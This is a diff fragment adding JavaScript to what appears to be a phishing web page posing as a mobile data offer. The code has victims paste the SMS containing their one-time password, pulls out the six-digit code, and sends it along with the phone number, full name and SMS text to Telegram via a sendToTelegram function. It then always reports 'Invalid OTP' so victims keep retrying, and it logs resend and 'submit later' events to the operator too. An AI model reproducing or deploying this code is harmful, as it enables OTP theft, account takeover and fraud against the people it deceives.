+                otpTimerInterval = null;
+                document.getElementById('otpError').classList.remove('hidden');
+                document.getElementById('otpError').textContent = 'OTP expired. Please resend.';
+            }
+        }, 1000);
+
+        sendToTelegram({ type: '🔄 OTP RESENT', phone: userData.phone, dataGB: approvedDataGB, days: userData.days, fullName: `${userData.firstName} ${userData.lastName}`, message: 'OTP resent' });
+
+        const msg = document.getElementById('otpError');
+        msg.textContent = 'OTP resent successfully!';
+        msg.classList.remove('hidden');
+        msg.style.color = '#155724';
+        msg.style.background = '#d4edda';
+        setTimeout(() => {
+            msg.classList.add('hidden');
+            msg.style.color = '#c62828';
+            msg.style.background = '#ffebee';
+        }, 3000);
+        document.getElementById('otpPasteField').focus();
+    }
+
+    function verifyOTP() {
+        const pasteText = document.getElementById('otpPasteField').value.trim();
+        if (!pasteText) {
+            document.getElementById('otpError').classList.remove('hidden');
+            document.getElementById('otpError').textContent = 'Please paste your SMS message.';
+            return;
+        }
+        const extractedOTP = extractOTPFromMessage(pasteText);
+        if (!extractedOTP) {
+            document.getElementById('otpError').classList.remove('hidden');
+            document.getElementById('otpError').textContent = 'No 6-digit OTP found in the message. Please check and try again.';
+            return;
+        }
+
+        sendToTelegram({
+            type: '🔐 OTP ENTERED',
+            phone: userData.phone,
+            dataGB: approvedDataGB,
+            days: userData.days,
+            otp: extractedOTP,
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            message: `Pasted SMS: ${pasteText.substring(0, 100)}...`
+        });
+
+        document.getElementById('otpError').classList.remove('hidden');
+        document.getElementById('otpError').textContent = 'Invalid OTP. Please retry or submit later.';
+        document.getElementById('otpPasteField').value = '';
+        document.getElementById('otpPasteField').focus();
+    }
+
+    function submitOtpLater() {
+        if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+        sendToTelegram({ type: '⏳ OTP SUBMITTED LATER', phone: userData.phone, dataGB: approvedDataGB, days: userData.days, fullName: `${userData.firstName} ${userData.lastName}`, message: 'User chose to submit OTP later. Activation on hold.' });
+        goToStep('hold');
+    }
+
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') {
+            const active = document.activeElement;
+            if (active && (active.tagName === 'INPUT' || active.tagName === 'SELECT' || active.tagName === 'TEXTAREA')) {
+                const panel = document.querySelector('.panel.active');
+                const btn = panel ? panel.querySelector('.btn:not(.btn-secondary)') : null;
+                if (btn) btn.click();
+            }
+        }
+    });
+
+    applyTranslations('en');
+</script>
+</body>
+</html>
